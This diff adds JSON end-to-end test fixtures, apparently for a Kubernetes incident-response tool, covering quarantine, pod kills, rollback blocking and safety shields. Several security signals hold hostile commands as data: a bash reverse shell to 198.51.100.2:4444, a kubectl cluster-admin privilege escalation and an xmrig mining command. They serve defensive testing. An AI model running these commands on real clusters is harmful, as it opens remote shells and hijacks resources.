@@ -1,0 +1,297 @@
+[
+  {
+    "id": "e2e-autonomous-reverse-shell-quarantine",
+    "track": "security",
+    "config": {
+      "mode": "autonomous",
+      "network_policy_cni": true
+    },
+    "deployments": [
+      {"name": "api", "namespace": "web", "replicas": 2}
+    ],
+    "pods": [
+      {"name": "api-7b", "namespace": "web", "owner_name": "api", "node_name": "worker-1"}
+    ],
+    "signal": {
+      "track": "security",
+      "namespace": "web",
+      "workload": "api",
+      "pod": "api-7b",
+      "node": "worker-1",
+      "rule": "Terminal shell in container",
+      "priority": "Critical",
+      "raw_args": "bash -i >& /dev/tcp/198.51.100.2/4444"
+    },
+    "expected_executed_action": "network_quarantine",
+    "assertions": {
+      "network_policies_count": 1,
+      "pod_quarantined_label": "true",
+      "incident_records_count": 1
+    }
+  },
+  {
+    "id": "e2e-no-netpol-cni-fallback",
+    "track": "security",
+    "config": {
+      "mode": "autonomous",
+      "network_policy_cni": false
+    },
+    "pods": [
+      {
+        "name": "api-7b",
+        "namespace": "web",
+        "owner_name": "api",
+        "logs": ["starting api", "bash -i >& /dev/tcp/198.51.100.2/4444"]
+      }
+    ],
+    "signal": {
+      "track": "security",
+      "namespace": "web",
+      "workload": "api",
+      "pod": "api-7b",
+      "rule": "Terminal shell in container",
+      "priority": "Critical",
+      "raw_args": "bash -i >& /dev/tcp/198.51.100.2/4444"
+    },
+    "expected_executed_action": "snapshot_and_kill",
+    "assertions": {
+      "deleted_pods": ["web/api-7b"],
+      "forensic_logs_non_empty": true
+    }
+  },
+  {
+    "id": "e2e-alert-only-blocks-rollback",
+    "track": "ops",
+    "config": {
+      "mode": "alert-only"
+    },
+    "deployments": [
+      {"name": "checkout", "namespace": "payments", "replicas": 3, "revision": 5, "previous_revision": 4}
+    ],
+    "pods": [
+      {"name": "checkout-6d9f-abc", "namespace": "payments", "owner_name": "checkout"}
+    ],
+    "signal": {
+      "track": "ops",
+      "namespace": "payments",
+      "workload": "checkout",
+      "pod": "checkout-6d9f-abc",
+      "reason": "CrashLoopBackOff",
+      "restart_count": 5,
+      "recent_rollout_age_sec": 120
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "deployment_revision": {"key": "payments/checkout", "value": 5},
+      "alerts_sent_min": 1
+    }
+  },
+  {
+    "id": "e2e-guarded-blocks-node-cordon",
+    "track": "ops",
+    "config": {
+      "mode": "guarded"
+    },
+    "nodes": [
+      {"name": "node-7", "ready": true, "unschedulable": false}
+    ],
+    "pods": [
+      {"name": "worker-1", "namespace": "default", "owner_name": "worker", "node_name": "node-7"}
+    ],
+    "signal": {
+      "track": "ops",
+      "namespace": "default",
+      "workload": "worker",
+      "pod": "worker-1",
+      "node": "node-7",
+      "reason": "NodeHasDiskPressure",
+      "details": "DiskPressure containerd hang"
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "node_unschedulable": {"key": "node-7", "value": false}
+    }
+  },
+  {
+    "id": "e2e-tier0-kube-system-shield",
+    "track": "security",
+    "config": {
+      "mode": "autonomous"
+    },
+    "pods": [
+      {"name": "coredns-1", "namespace": "kube-system", "owner_name": "coredns"}
+    ],
+    "signal": {
+      "track": "security",
+      "namespace": "kube-system",
+      "workload": "coredns",
+      "pod": "coredns-1",
+      "rule": "Terminal shell in container",
+      "priority": "Critical",
+      "raw_args": "bash -i >& /dev/tcp/198.51.100.2/4444"
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "network_policies_count": 0,
+      "deleted_pods": []
+    }
+  },
+  {
+    "id": "e2e-tier0-critical-label-shield",
+    "track": "security",
+    "config": {
+      "mode": "autonomous"
+    },
+    "deployments": [
+      {"name": "postgres-proxy", "namespace": "data", "replicas": 2}
+    ],
+    "pods": [
+      {
+        "name": "postgres-proxy-0",
+        "namespace": "data",
+        "owner_name": "postgres-proxy",
+        "labels": {"sentinel.laya.io/critical": "true"}
+      }
+    ],
+    "signal": {
+      "track": "security",
+      "namespace": "data",
+      "workload": "postgres-proxy",
+      "pod": "postgres-proxy-0",
+      "rule": "K8s Privilege Escalation",
+      "priority": "Critical",
+      "raw_args": "kubectl create clusterrolebinding pwn --clusterrole=cluster-admin",
+      "labels": {"sentinel.laya.io/critical": "true"}
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "deployment_replicas": {"key": "data/postgres-proxy", "value": 2},
+      "network_policies_count": 0
+    }
+  },
+  {
+    "id": "e2e-gitops-argocd-blocks-rollback",
+    "track": "ops",
+    "config": {
+      "mode": "autonomous"
+    },
+    "deployments": [
+      {"name": "checkout", "namespace": "payments", "replicas": 3, "revision": 8, "previous_revision": 7}
+    ],
+    "pods": [
+      {
+        "name": "checkout-89a",
+        "namespace": "payments",
+        "owner_name": "checkout",
+        "annotations": {"argocd.argoproj.io/tracking-id": "checkout:apps/Deployment:payments/checkout"}
+      }
+    ],
+    "signal": {
+      "track": "ops",
+      "namespace": "payments",
+      "workload": "checkout",
+      "pod": "checkout-89a",
+      "reason": "CrashLoopBackOff",
+      "restart_count": 4,
+      "recent_rollout_age_sec": 90,
+      "annotations": {"argocd.argoproj.io/tracking-id": "checkout:apps/Deployment:payments/checkout"}
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "deployment_revision": {"key": "payments/checkout", "value": 8}
+    }
+  },
+  {
+    "id": "e2e-workload-annotation-override",
+    "track": "security",
+    "config": {
+      "mode": "autonomous"
+    },
+    "pods": [
+      {
+        "name": "legacy-app-1",
+        "namespace": "apps",
+        "owner_name": "legacy-app",
+        "annotations": {"sentinel.laya.io/mode": "alert-only"}
+      }
+    ],
+    "signal": {
+      "track": "security",
+      "namespace": "apps",
+      "workload": "legacy-app",
+      "pod": "legacy-app-1",
+      "rule": "Outbound Connection to C2 or Mining Pool",
+      "priority": "Critical",
+      "raw_args": "./xmrig -o stratum+tcp://pool.example:3333",
+      "annotations": {"sentinel.laya.io/mode": "alert-only"}
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "deleted_pods": []
+    }
+  },
+  {
+    "id": "e2e-reexploit-3x-escalates-to-scale-zero",
+    "track": "security",
+    "config": {
+      "mode": "autonomous",
+      "cooldown_seconds": 0,
+      "reexploit_threshold": 3
+    },
+    "deployments": [
+      {"name": "api", "namespace": "web", "replicas": 3}
+    ],
+    "pods": [
+      {"name": "api-1", "namespace": "web", "owner_name": "api"}
+    ],
+    "repeat": 3,
+    "signal": {
+      "track": "security",
+      "namespace": "web",
+      "workload": "api",
+      "pod": "api-1",
+      "rule": "Terminal shell in container",
+      "priority": "Critical",
+      "raw_args": "bash -i >& /dev/tcp/198.51.100.2/4444",
+      "image_digest": "ghcr.io/org/api@sha256:deadbeef"
+    },
+    "expected_executed_action": "quarantine_workload",
+    "assertions": {
+      "deployment_replicas": {"key": "web/api", "value": 0},
+      "incident_records_count": 3
+    }
+  },
+  {
+    "id": "e2e-global-circuit-breaker",
+    "track": "ops",
+    "config": {
+      "mode": "autonomous",
+      "global_circuit_breaker_ratio": 0.15
+    },
+    "total_workloads": 10,
+    "pre_failures": [
+      ["ns1", "svc-a"],
+      ["ns2", "svc-b"],
+      ["ns3", "svc-c"]
+    ],
+    "pods": [
+      {"name": "indexer-0", "namespace": "search", "owner_name": "indexer"}
+    ],
+    "signal": {
+      "track": "ops",
+      "namespace": "search",
+      "workload": "indexer",
+      "pod": "indexer-0",
+      "reason": "OOMKilled",
+      "oom_killed": true,
+      "restart_count": 3,
+      "recent_rollout_age_sec": 7200,
+      "details": "exit_code=137"
+    },
+    "expected_executed_action": "alert_only",
+    "assertions": {
+      "deleted_pods": [],
+      "circuit_breaker_open": true
+    }
+  }
+]
